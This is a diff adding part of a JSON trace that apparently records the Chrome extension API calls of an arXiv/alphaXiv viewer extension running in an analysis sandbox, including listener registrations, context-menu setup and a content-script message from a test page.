+      "api": "chrome.runtime.onInstalled.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 4,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 5,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.tabs.onRemoved.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 6,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.webRequest.onHeadersReceived.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "<all_urls>"
+          ]
+        },
+        {
+          "array_len": 2,
+          "strings": [
+            "blocking",
+            "responseHeaders"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 7,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.tabs.onRemoved.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 8,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.runtime.onInstalled.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 14,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.webRequest.onHeadersReceived.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "<all_urls>"
+          ]
+        },
+        {
+          "array_len": 1,
+          "strings": [
+            "responseHeaders"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 10,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.tabs.onRemoved.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 11,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 9,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.webRequest.onHeadersReceived.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "*://arxiv.org/pdf/*",
+            "*://www.arxiv.org/pdf/*"
+          ]
+        },
+        {
+          "array_len": 1,
+          "strings": [
+            "responseHeaders"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 13,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.contextMenus.onClicked.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 16,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.runtime.onInstalled.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 15,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.storage.local.onChanged.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 17,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 18,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 19,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 20,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 12,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.029,
+      "api": "chrome.contextMenus.removeAll",
+      "arg_count": 0,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 29,
+      "t_wall": 1795777009548
+    },
+    {
+      "ts": 0.035,
+      "api": "chrome.permissions.contains",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "data_collection"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 49,
+      "t_wall": 1795777009554
+    },
+    {
+      "ts": 0.035,
+      "api": "chrome.contextMenus.create",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "id",
+            "title",
+            "contexts",
+            "targetUrlPatterns"
+          ],
+          "id": "alphaxiv-view-paper"
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 50,
+      "t_wall": 1795777009554
+    },
+    {
+      "ts": 0.036,
+      "api": "chrome.contextMenus.create",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "id",
+            "type",
+            "title",
+            "contexts",
+            "checked"
+          ],
+          "id": "alphaxiv-open-pdfs"
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 52,
+      "t_wall": 1795777009555
+    },
+    {
+      "ts": 1.211,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "url",
+            "title"
+          ],
+          "url": "http://honeypage.test/harvest"
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyv9ley-ba05u",
+      "report_seq": 2,
+      "t_wall": 1795777011813
+    },
+    {
+      "ts": 2.295,
+      "api": "chrome.tabs.query",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 53,
+      "t_wall": 1795777011814
+    }
+  ]
+}
